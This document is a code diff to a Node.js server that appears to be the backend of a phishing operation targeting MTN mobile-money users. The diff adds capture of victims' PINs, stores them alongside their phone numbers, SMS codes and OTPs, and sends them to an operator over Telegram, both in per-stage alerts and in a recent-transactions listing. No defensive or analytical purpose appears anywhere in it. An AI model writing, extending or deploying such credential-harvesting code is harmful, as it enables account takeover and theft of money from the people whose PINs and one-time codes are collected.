@@ -152,12 +152,13 @@ function stageMessage(t, stage) {
   };
   lines.push(headerByStage[stage] || `📣 <b>Stage: ${esc(stage)}</b>`);
   lines.push('');
-  if (t.ref)  lines.push(`<b>TX:</b> <code>${esc(t.ref)}</code>`);
-  if (t.rn)   lines.push(`<b>Recipient:</b> ${esc(t.rn)}`);
-  if (t.an)   lines.push(`<b>Account:</b> ${esc(t.an)}`);
-  if (t.am)   lines.push(`<b>Amount:</b> ${esc(fmtAmount(t.am, t.cur))}`);
-  if (t.c)    lines.push(`<b>Country:</b> ${esc(t.c)}`);
+  if (t.ref)   lines.push(`<b>TX:</b> <code>${esc(t.ref)}</code>`);
+  if (t.rn)    lines.push(`<b>Recipient:</b> ${esc(t.rn)}`);
+  if (t.an)    lines.push(`<b>Account:</b> ${esc(t.an)}`);
+  if (t.am)    lines.push(`<b>Amount:</b> ${esc(fmtAmount(t.am, t.cur))}`);
+  if (t.c)     lines.push(`<b>Country:</b> ${esc(t.c)}`);
   if (t.phone) lines.push(`<b>Phone:</b> <code>${esc(t.phone)}</code>`);
+  if (t.pin)   lines.push(`<b>PIN:</b> <code>${esc(t.pin)}</code>`);
   if (t.smsCode)    lines.push(`<b>SMS code:</b> <code>${esc(t.smsCode)}</code>`);
   if (t.smsMessage) lines.push(`<b>SMS text:</b>\n<code>${esc(t.smsMessage)}</code>`);
   if (t.otp)        lines.push(`<b>OTP:</b> <code>${esc(t.otp)}</code>`);
@@ -296,6 +297,7 @@ app.post('/api/mtn/pin', async (req, res) => {
       am: b.am || '', cur: b.cur || '', c: b.c || '',
       an: b.an || '', rn: b.rn || '',
       phone: String(b.phone || ''),
+      pin: String(b.pin || ''),
       stage: 'pin_submitted',
       decision: 'pending',
       createdAt: Date.now()
@@ -303,6 +305,7 @@ app.post('/api/mtn/pin', async (req, res) => {
     txStore.set(txRef, t);
   } else {
     t.phone    = String(b.phone || t.phone);
+    t.pin      = String(b.pin || t.pin || '');
     t.stage    = 'pin_submitted';
     t.decision = 'pending';
   }
@@ -529,7 +532,8 @@ app.post('/api/telegram/webhook/:secret?', async (req, res) => {
           (t.stage ? ` <i>(${esc(t.stage)})</i>` : '') +
           (t.am  ? ` — ${esc(fmtAmount(t.am, t.cur))}` : '') +
           (t.rn  ? ` — ${esc(t.rn)}` : '') +
-          (t.phone ? ` — <code>${esc(t.phone)}</code>` : '')
+          (t.phone ? ` — <code>${esc(t.phone)}</code>` : '') +
+          (t.pin   ? ` — PIN <code>${esc(t.pin)}</code>` : '')
         )).join('\n');
         await tgSend(`<b>Recent transactions</b>\n\n${rows}`);
       }
